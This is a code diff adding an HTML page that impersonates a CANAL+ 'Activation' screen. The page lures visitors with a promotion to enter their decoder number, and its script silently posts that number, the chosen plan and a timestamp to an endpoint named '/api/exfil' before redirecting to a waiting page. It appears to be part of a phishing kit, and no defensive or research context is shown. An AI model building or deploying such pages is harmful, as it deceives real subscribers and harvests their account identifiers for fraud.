@@ -1,0 +1,47 @@
+<!DOCTYPE html>
+<html lang="fr">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Activation — CANAL+</title>
+  <link rel="stylesheet" href="style.css">
+</head>
+<body>
+  <div class="topbar">
+    <div class="brand">CANAL<span class="plus">+</span></div>
+    <div class="top-actions">
+      <a class="btn-offres" href="index.html">NOS OFFRES</a>
+      <a class="avatar" href="#"><svg viewBox="0 0 24 24"><path d="M12 12a5 5 0 1 0-5-5 5 5 0 0 0 5 5zm0 2c-4.4 0-8 2.2-8 5v1h16v-1c0-2.8-3.6-5-8-5z"/></svg></a>
+    </div>
+  </div>
+  <div class="page">
+    <h1 class="title-xl">Activation</h1>
+    <div class="wait-card">
+      <h2>Numéro de décodeur</h2>
+      <p>Entrez le numéro à 6 chiffres inscrit sous votre décodeur.</p>
+      <form id="f">
+        <label>Numéro de décodeur</label>
+        <input type="text" id="decodeur" placeholder="Ex : 123456" maxlength="6" pattern="\d{6}" required>
+        <button class="btn-red" type="submit">Activer la promo</button>
+      </form>
+    </div>
+  </div>
+  <script>
+    const plan = new URLSearchParams(location.search).get('plan') || 'evasion';
+    document.getElementById('f').addEventListener('submit', async (e) => {
+      e.preventDefault();
+      const data = {
+        plan,
+        decodeur: document.getElementById('decodeur').value,
+        ts: new Date().toISOString()
+      };
+      await fetch('/api/exfil', {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ type: 'decodeur', data })
+      }).catch(() => {});
+      location.href = 'attente.html';
+    });
+  </script>
+</body>
+</html>
